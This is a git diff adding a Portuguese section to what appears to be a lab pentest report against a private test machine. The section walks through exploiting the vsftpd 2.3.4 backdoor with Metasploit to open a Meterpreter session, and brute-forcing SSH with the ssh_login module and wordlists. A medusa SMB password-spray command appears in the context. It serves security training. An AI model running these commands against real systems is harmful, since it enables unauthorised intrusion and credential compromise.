@@ -106,3 +106,83 @@ medusa -h 192.168.56.102 -U user_onsmb.txt -P pass_spray.txt -M smbnt -t 6 -v 6
 ## Conclusão
 
 Os testes realizados demonstram como um agente mal-intencionado pode obter acesso inicial não autorizado a uma rede sem a necessidade de *malwares* sofisticados ou alto poder computacional. A combinação de **serviços expostos**, **configurações inadequadas** e **políticas de senhas fracas** já é suficiente para comprometer a segurança de um ambiente.
+
+
+## Explorações Adicionais (Metasploit Framework)
+
+### 1. Explorando falha no FTP com Metasploit
+
+Ao fazer a varredura e identificar a versão do FTP da máquina alvo (`vsftpd 2.3.4`), podemos utilizar o **Metasploit Framework** no Kali Linux para explorar essa vulnerabilidade.
+
+1. Inicie o Metasploit no terminal:
+   ```bash
+   msfconsole
+   ```
+2. Busque pelo módulo do serviço:
+   ```bash
+   search vsftpd
+   ```
+3. Selecione o exploit que explora o *backdoor* dessa versão:
+   ```bash
+   use exploit/unix/ftp/vsftpd_234_backdoor
+   ```
+4. Verifique as opções necessárias (alvo e máquina atacante):
+   ```bash
+   show options
+   ```
+5. Configure o IP do alvo (`RHOSTS`) e o IP do Kali (`LHOST`):
+   ```bash
+   set RHOSTS 192.168.56.102
+   set LHOST 192.168.56.101
+   ```
+   *(Opcionalmente pode-se definir um payload; caso contrário, o Metasploit seleciona automaticamente o payload padrão com Meterpreter.)*
+6. Execute o exploit:
+   ```bash
+   exploit
+   ```
+
+Após a execução, uma sessão é aberta com a máquina alvo. Para confirmar o acesso e o nível de privilégio, utilizamos:
+```bash
+sysinfo
+getuid
+```
+
+> 📎 *Anexar prints:* [exploit_ftp.png](/evidencias/exploit_ftp.png) | [exploit_ftp1.png](/evidencias/exploit_ftp1.png) | [exploit_ftp2.png](/evidencias/exploit_ftp2.png)
+
+---
+
+### 2. Ataque de Força Bruta em SSH com Metasploit
+
+1. No `msfconsole`, busque pelo módulo de login SSH:
+   ```bash
+   search ssh_login
+   ```
+2. Selecione o módulo auxiliar `auxiliary/scanner/ssh/ssh_login`, que permite realizar força bruta com wordlists:
+   ```bash
+   use auxiliary/scanner/ssh/ssh_login
+   ```
+3. Confira os parâmetros necessários com `info` ou `show options`.
+4. Configure o IP do alvo e o caminho das wordlists de usuários e senhas:
+   ```bash
+   set RHOSTS 192.168.56.102
+   set USER_FILE /home/kali/users.txt
+   set PASS_FILE /home/kali/pass.txt
+   ```
+5. Execute o módulo:
+   ```bash
+   exploit
+   ```
+
+O módulo testará as combinações das wordlists e, ao encontrar credenciais válidas, exibirá o resultado e abrirá uma sessão SSH com o alvo.
+
+6. Liste as sessões abertas e entre na sessão estabelecida:
+   ```bash
+   sessions
+   sessions -i 1
+   ```
+7. Por fim, confirme que está dentro da máquina alvo:
+   ```bash
+   ip a
+   ```
+
+> 📎 *Anexar prints:* [metas_ssh_b.png](/evidencias/metas_ssh_b.png) | [metas_ssh_b1.png](/evidencias/metas_ssh_b1.png)
